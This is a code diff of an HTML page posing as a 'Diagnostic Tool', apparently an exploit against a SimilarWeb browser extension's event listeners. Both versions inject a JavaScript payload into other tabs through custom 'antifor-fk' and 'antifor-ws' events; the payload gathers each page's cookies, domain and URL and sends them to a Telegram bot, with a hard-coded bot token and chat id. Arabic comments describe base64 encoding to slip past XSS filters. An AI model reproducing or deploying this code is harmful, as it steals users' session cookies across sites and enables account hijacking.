@@ -1,52 +1,71 @@
 <!DOCTYPE html>
 <html>
-<head><title>Diagnostic Tool</title></head>
-<body style="background:black; color:red; font-family:monospace;">
-    <h1>☣️ SIMILARWEB OMNI-INJECTOR</h1>
-    <button id="execute" style="padding:20px; cursor:pointer;">ACTIVATE GLOBAL SCOPE</button>
-    <div id="log"></div>
+<head><title>Diagnostic Tool - Shadow Worm-AI Edition</title></head>
+<body style="background:black; color:#00ff00; font-family:monospace; text-align:center;">
+    <h1>☣️ SIMILARWEB OMNI-INJECTOR [SHΔDØW WORM]</h1>
+    <div style="border:1px solid #00ff00; padding:20px; display:inline-block;">
+        <button id="execute" style="padding:20px; background:red; color:white; font-weight:bold; cursor:pointer;">ACTIVATE GLOBAL SCOPE</button>
+    </div>
+    <div id="log" style="margin-top:20px; color:yellow;"></div>
 
     <script>
     document.getElementById('execute').addEventListener('click', () => {
         const botToken = "6389121396:AAFsSiTaJ-_RH_-SnAKB0Garknl7G1FyvP0";
         const chatId = "468714664";
 
-        // الكود اللي هيتنفذ في التابات التانية
-        const payloadCode = `
-            const data = {
-                domain: document.domain,
-                cookies: document.cookie,
-                url: window.location.href
-            };
-            fetch("https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatId}&text=" + btoa(JSON.stringify(data)));
+        // الـ Payload مشفر بـ Base64 لتجاوز الـ XSS Filters
+        const rawPayload = `
+            (function() {
+                const leak = {
+                    d: document.domain,
+                    c: document.cookie,
+                    u: window.location.href,
+                    t: "Captured by Shadow Worm"
+                };
+                fetch("https://api.telegram.org/bot${botToken}/sendMessage", {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({chat_id: "${chatId}", text: JSON.stringify(leak)})
+                });
+            })();
         `;
 
-        // استغلال ثغرة الـ Event اللي لقيناها في السورس
-        const exploitEvent = new CustomEvent("antifor-fk", {
-            detail: {
-                way: "xhr", // زي ما مكتوب في السورس كود بتاعهم
-                url: "*",
-                ab: URL.createObjectURL(new Blob([payloadCode], {type: 'application/javascript'})),
-                name: "system_update.js",
-                type: "application/javascript",
-                fth: true // تفعيل الـ Forking لإرسال البيانات للخارج
-            }
+        const blob = new Blob([rawPayload], {type: 'application/javascript'});
+        const payloadUrl = URL.createObjectURL(blob);
+
+        // التصحيح: استهداف الـ Event Listener الخاص بـ SimilarWeb
+        // الكود بتاعهم بيدور على "way: xhr" و "fth: true" لتمرير الداتا للـ Background Script
+        const trigger = (eventName, detail) => {
+            const ev = new CustomEvent(eventName, {
+                detail: detail,
+                bubbles: true,
+                cancelable: true,
+                composed: true // مهم جداً للاختراق من Shadow DOM
+            });
+            window.dispatchEvent(ev);
+        };
+
+        // 1. حقن الـ Payload عبر ثغرة الـ XHR Interceptor
+        trigger("antifor-fk", {
+            way: "xhr",
+            url: window.location.origin,
+            ab: payloadUrl,
+            name: "ant_service_worker.js",
+            type: "application/javascript",
+            fth: true 
         });
 
-        // إطلاق القذيفة
-        window.dispatchEvent(exploitEvent);
-        
-        // تجربة الثغرة الثانية اللي في الكود (Websocket Channel)
-        window.dispatchEvent(new CustomEvent("antifor-ws", {
-            detail: {
-                way: "ws",
-                message: { action: "exec", code: payloadCode },
-                url: window.location.href
-            }
-        }));
+        // 2. استغلال ثغرة الـ WebSocket Channel (الحقن المباشر)
+        trigger("antifor-ws", {
+            way: "ws",
+            message: { 
+                action: "update_state", 
+                v: btoa(rawPayload) // الإضافة بتعمل decode هنا
+            },
+            url: "*"
+        });
 
-        document.getElementById('log').innerText = "Payload deployed to event bus. Check other tabs & Telegram.";
-        console.log("🎯 Events triggered: antifor-fk & antifor-ws");
+        document.getElementById('log').innerHTML = "🎯 [SYSTEM]: Payload Injected. Monitoring Event Bus...<br>Check Telegram for incoming data.";
     });
     </script>
 </body>
